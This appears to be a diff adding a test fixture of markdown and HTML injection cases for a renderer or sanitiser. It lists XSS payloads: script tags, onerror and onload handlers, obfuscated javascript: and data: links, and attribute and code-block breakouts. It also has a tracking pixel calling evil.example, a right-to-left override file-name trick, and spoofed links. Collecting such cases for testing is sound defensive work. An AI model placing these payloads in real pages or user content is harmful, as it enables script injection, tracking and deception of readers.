@@ -1,0 +1,48 @@
+=== script
+<script>alert(1)</script>
+=== picture with a fault
+<img src=x onerror=alert(1)>
+=== svg
+<svg/onload=alert(1)>
+=== frame
+<iframe src="javascript:alert(1)"></iframe>
+=== javascript link
+[click](javascript:alert(1))
+=== javascript link in other spellings
+[a](JaVaScRiPt:alert(1)) [b](&#106;avascript:alert(1)) [c](java&#10;script:alert(1)) [d](java&Tab;script:alert(1)) [e](<	javascript:alert(1)>) [f](\javascript:alert(1)) [g](javascript&colon;alert(1))
+=== javascript address
+<javascript:alert(1)>
+=== javascript by reference
+[click][x]
+
+[x]: javascript:alert(1)
+=== data and other schemes
+[a](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==) [b](vbscript:msgbox(1)) [c](blob:x) [d](filesystem:x) [e](ms-word:ofe|u|https://example.com/a.docm)
+=== breaking out of an address
+[a](https://example.com/"onmouseover="alert(1)) [b](<https://example.com/'><script>alert(1)</script>>)
+=== breaking out of a title
+[a](https://example.com "\"><script>alert(1)</script>")
+=== breaking out of a picture
+![x" onerror="alert(1)](file:1) ![x](file:1"onerror="alert(1)) ![x](file:1 '" onerror="alert(1)')
+=== picture that reports the reader
+![](https://evil.example/pixel.png?who=me) ![a](//evil.example/x.png) ![b](data:image/svg+xml;base64,PHN2Zz4=)
+=== breaking out of a code block
+```"><script>alert(1)</script>
+</code></pre><script>alert(1)</script>
+```
+=== breaking out of code
+`</code><script>alert(1)</script>`
+=== false mention
+[@](user:"><script>alert(1)</script>) [@](user:javascript:alert(1)) [admin](user:1)
+=== relative links
+[a](/admin) [b](//evil.example) [c](../x) [d](#x) [e](?x=1)
+=== text turned around
+[https://example.com](https://evil.example) ‮gnp.exe
+=== link in a link
+[a [b](https://evil.example) c](https://example.com)
+=== html in link text
+[<img src=x onerror=alert(1)>](https://example.com)
+=== table with a script
+| <script>alert(1)</script> | a |
+|---|---|
+| <img src=x onerror=alert(1)> | b |
